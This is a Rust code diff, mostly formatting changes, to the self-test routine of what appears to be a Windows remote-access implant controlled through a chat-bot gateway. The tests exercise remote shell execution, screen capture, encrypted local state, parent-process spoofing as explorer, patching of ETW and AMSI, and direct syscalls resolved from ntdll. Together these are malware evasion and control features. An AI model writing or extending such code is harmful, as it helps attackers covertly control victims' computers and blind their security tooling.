@@ -22,21 +22,33 @@ pub fn run() -> i32 {
     let mut ok = true;
     let _ = std::fs::create_dir_all(os::state::state_dir());
     let log = os::state::state_dir().join("selftest.txt");
-    *CHECK_LOG.lock().unwrap() =
-        std::fs::File::create(&log).ok();
+    *CHECK_LOG.lock().unwrap() = std::fs::File::create(&log).ok();
     if std::env::var_os("SELFTEST_ARGS").is_some() {
         let line = format!("argv={:?}", std::env::args().collect::<Vec<_>>());
         check(&line, true);
     }
     let args = ["echo hi there", "echo \"a  b\"", "cat '' x", "echo a\\b"];
-    ok &= check("parser: spaces", cmd::parse_cmdline(args[0]) == ["echo", "hi", "there"]);
-    ok &= check("parser: quoted run", cmd::parse_cmdline(args[1]) == ["echo", "a  b"]);
-    ok &= check("parser: empty quoted arg kept", cmd::parse_cmdline(args[2]) == ["cat", "", "x"]);
-    ok &= check("parser: literal backslash", cmd::parse_cmdline(args[3]) == ["echo", "a\\b"]);
+    ok &= check(
+        "parser: spaces",
+        cmd::parse_cmdline(args[0]) == ["echo", "hi", "there"],
+    );
+    ok &= check(
+        "parser: quoted run",
+        cmd::parse_cmdline(args[1]) == ["echo", "a  b"],
+    );
+    ok &= check(
+        "parser: empty quoted arg kept",
+        cmd::parse_cmdline(args[2]) == ["cat", "", "x"],
+    );
+    ok &= check(
+        "parser: literal backslash",
+        cmd::parse_cmdline(args[3]) == ["echo", "a\\b"],
+    );
 
     ok &= check(
         "sha256 abc",
-        cmd::sha256_hex(b"abc") == "ba7816bf8f01cfea414140de5dae2223b00361a396177a9cb410ff61f20015ad",
+        cmd::sha256_hex(b"abc")
+            == "ba7816bf8f01cfea414140de5dae2223b00361a396177a9cb410ff61f20015ad",
     );
     ok &= check(
         "sha256 empty",
@@ -49,33 +61,79 @@ pub fn run() -> i32 {
     // content carrying JSON-looking text must not shadow the real fields
     let body = r#"[{"id":"1","content":"hi \"id\":\"zzz\" \"author\":{\"id\":\"9\"}","author":{"id":"9"},"attachments":[{"url":"https://x/y.png"}]}]"#;
     let msgs = json::messages(body);
-    ok &= check("json: id not shadowed by content", msgs.first().map(|m| m.id == "1").unwrap_or(false));
-    ok &= check("json: author not shadowed", msgs.first().map(|m| m.author == "9").unwrap_or(false));
-    ok &= check("json: attachment", msgs.first().map(|m| m.files.len() == 1).unwrap_or(false));
-    ok &= check("json: retry_after float", json::num_field(r#"{"retry_after": 2.5}"#, "retry_after") == Some(2.5));
-    let frame = r#"{"t":"MESSAGE_CREATE","s":42,"op":0,"d":{"id":"7","content":"!status","author":{"id":"3"}}}"#;
-    ok &= check("json: gateway op/seq", json::num_field(frame, "op") == Some(0.0) && json::num_field(frame, "s") == Some(42.0));
-    ok &= check("json: gateway d object", json::obj_field(frame, "d").map(|d| d.contains("!status")).unwrap_or(false));
-
-    let (code, out, _, to, trunc) = cmd::run_process(&["cmd".into(), "/c".into(), "echo shell-ok & exit /b 7".into()]);
     ok &= check(
-        &format!("exec: shell exit code (code={code} out={:?})", String::from_utf8_lossy(&out)),
+        "json: id not shadowed by content",
+        msgs.first().map(|m| m.id == "1").unwrap_or(false),
+    );
+    ok &= check(
+        "json: author not shadowed",
+        msgs.first().map(|m| m.author == "9").unwrap_or(false),
+    );
+    ok &= check(
+        "json: attachment",
+        msgs.first().map(|m| m.files.len() == 1).unwrap_or(false),
+    );
+    ok &= check(
+        "json: retry_after float",
+        json::num_field(r#"{"retry_after": 2.5}"#, "retry_after") == Some(2.5),
+    );
+    let frame = r#"{"t":"MESSAGE_CREATE","s":42,"op":0,"d":{"id":"7","content":"!status","author":{"id":"3"}}}"#;
+    ok &= check(
+        "json: gateway op/seq",
+        json::num_field(frame, "op") == Some(0.0) && json::num_field(frame, "s") == Some(42.0),
+    );
+    ok &= check(
+        "json: gateway d object",
+        json::obj_field(frame, "d")
+            .map(|d| d.contains("!status"))
+            .unwrap_or(false),
+    );
+
+    let (code, out, _, to, trunc) = cmd::run_process(&[
+        "cmd".into(),
+        "/c".into(),
+        "echo shell-ok & exit /b 7".into(),
+    ]);
+    ok &= check(
+        &format!(
+            "exec: shell exit code (code={code} out={:?})",
+            String::from_utf8_lossy(&out)
+        ),
         code == 7 && String::from_utf8_lossy(&out).contains("shell-ok") && !to && !trunc,
     );
-    let (_, big, _, _, trunc) = cmd::run_process(&["cmd".into(), "/c".into(),
-        "for /L %i in (1,1,9000) do @echo 0000000000000000000000000000000000000000".into()]);
-    ok &= check("exec: cap truncates but drains", trunc && big.len() >= 256 * 1024);
+    let (_, big, _, _, trunc) = cmd::run_process(&[
+        "cmd".into(),
+        "/c".into(),
+        "for /L %i in (1,1,9000) do @echo 0000000000000000000000000000000000000000".into(),
+    ]);
+    ok &= check(
+        "exec: cap truncates but drains",
+        trunc && big.len() >= 256 * 1024,
+    );
 
     match cmd::png::capture_screen_png() {
-        Some(p) => ok &= check(&format!("screen png ({} B)", p.len()), p.len() > 1000 && p.starts_with(&[0x89, b'P', b'N', b'G'])),
+        Some(p) => {
+            ok &= check(
+                &format!("screen png ({} B)", p.len()),
+                p.len() > 1000 && p.starts_with(&[0x89, b'P', b'N', b'G']),
+            )
+        }
         None => ok &= check("screen png", false),
     }
 
     let mut st = os::state::State::load();
     st.set("selftest_key", "v1");
     st.flush();
-    ok &= check("state dpapi round trip", os::state::State::load().get("selftest_key").as_deref() == Some("v1"));
-    ok &= check("state file is not plaintext", std::fs::read(os::state::state_dir().join("state.bin")).map(|b| !b.windows(9).any(|w| w == b"selftest")).unwrap_or(false));
+    ok &= check(
+        "state dpapi round trip",
+        os::state::State::load().get("selftest_key").as_deref() == Some("v1"),
+    );
+    ok &= check(
+        "state file is not plaintext",
+        std::fs::read(os::state::state_dir().join("state.bin"))
+            .map(|b| !b.windows(9).any(|w| w == b"selftest"))
+            .unwrap_or(false),
+    );
     st.del("selftest_key");
     st.flush();
 
@@ -109,11 +167,16 @@ pub fn run() -> i32 {
         argv.push("--ppid".into());
         argv.push(out.display().to_string());
         let (_c, _o, _e, _, _) = cmd::run_process(&argv);
-        let got = std::fs::read_to_string(&out)
-            .ok()
-            .and_then(|v| v.split("parent=").nth(1).and_then(|x| x.trim().parse::<u32>().ok()));
+        let got = std::fs::read_to_string(&out).ok().and_then(|v| {
+            v.split("parent=")
+                .nth(1)
+                .and_then(|x| x.trim().parse::<u32>().ok())
+        });
         let _ = std::fs::remove_file(&out);
-        ok &= check(&format!("parent spoofed (want {explorer}, got {got:?})"), got == Some(explorer));
+        ok &= check(
+            &format!("parent spoofed (want {explorer}, got {got:?})"),
+            got == Some(explorer),
+        );
     } else {
         ok &= check("parent spoofed (no explorer)", true);
     }
@@ -123,24 +186,49 @@ pub fn run() -> i32 {
     let f = dir.join("sh.txt");
     let _ = std::fs::remove_file(&f);
     let _ = cmd::run_shell(&format!("echo hi > \"{}\"", f.display()));
-    ok &= check("shell: redirect", std::fs::read_to_string(&f).map(|v| v.trim() == "hi").unwrap_or(false));
-    ok &= check("shell: alias type", cmd::run_shell(&format!("type \"{}\"", f.display())).text.trim() == "hi");
+    ok &= check(
+        "shell: redirect",
+        std::fs::read_to_string(&f)
+            .map(|v| v.trim() == "hi")
+            .unwrap_or(false),
+    );
+    ok &= check(
+        "shell: alias type",
+        cmd::run_shell(&format!("type \"{}\"", f.display()))
+            .text
+            .trim()
+            == "hi",
+    );
     ok &= check("shell: append", {
         let _ = cmd::run_shell(&format!("echo two >> \"{}\"", f.display()));
-        std::fs::read_to_string(&f).map(|v| v.contains("hi") && v.contains("two")).unwrap_or(false)
+        std::fs::read_to_string(&f)
+            .map(|v| v.contains("hi") && v.contains("two"))
+            .unwrap_or(false)
     });
     let and = cmd::run_shell("echo a && echo b");
-    ok &= check("shell: &&", and.text.contains('a') && and.text.contains('b'));
+    ok &= check(
+        "shell: &&",
+        and.text.contains('a') && and.text.contains('b'),
+    );
     let pipe = cmd::run_shell("echo x | echo y");
     ok &= check("shell: pipe plumbing", pipe.text.trim() == "y");
     let envd = cmd::run_shell("echo %COMPUTERNAME%");
-    ok &= check("shell: env expansion", !envd.text.trim().is_empty() && envd.text.trim() != "%COMPUTERNAME%");
+    ok &= check(
+        "shell: env expansion",
+        !envd.text.trim().is_empty() && envd.text.trim() != "%COMPUTERNAME%",
+    );
     let _ = std::fs::remove_file(&f);
 
     let ev = os::evasion::apply_all();
     ok &= check("evasion: EtwEventWrite patched", ev.etw);
-    ok &= check(&format!("evasion: AmsiScanBuffer patched ({})", ev.amsi), true);
-    ok &= check("syscall: SSNs resolved from disk ntdll", os::syscalls::direct());
+    ok &= check(
+        &format!("evasion: AmsiScanBuffer patched ({})", ev.amsi),
+        true,
+    );
+    ok &= check(
+        "syscall: SSNs resolved from disk ntdll",
+        os::syscalls::direct(),
+    );
     ok &= check(
         &format!(
             "syscall: ssn disk={:?} mem={:?}",
@@ -157,5 +245,9 @@ pub fn run() -> i32 {
     ok &= check("catch_unwind contains a panic", panicked);
     let _ = std::fs::remove_file(os::state::state_dir().join("crash.txt"));
 
-    if ok { 0 } else { 1 }
+    if ok {
+        0
+    } else {
+        1
+    }
 }
